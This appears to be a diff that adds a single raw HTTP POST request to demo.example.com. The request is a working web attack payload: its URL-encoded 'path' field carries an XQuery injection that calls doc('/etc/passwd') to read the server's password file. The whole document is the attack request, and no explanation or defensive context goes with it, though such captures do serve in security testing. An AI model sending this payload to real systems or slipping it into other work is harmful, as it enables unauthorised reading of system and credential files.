@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 53
+Connection: close
+
+path=for%0a$u%0ain%0adoc('/etc/passwd')%0areturn%0a$u
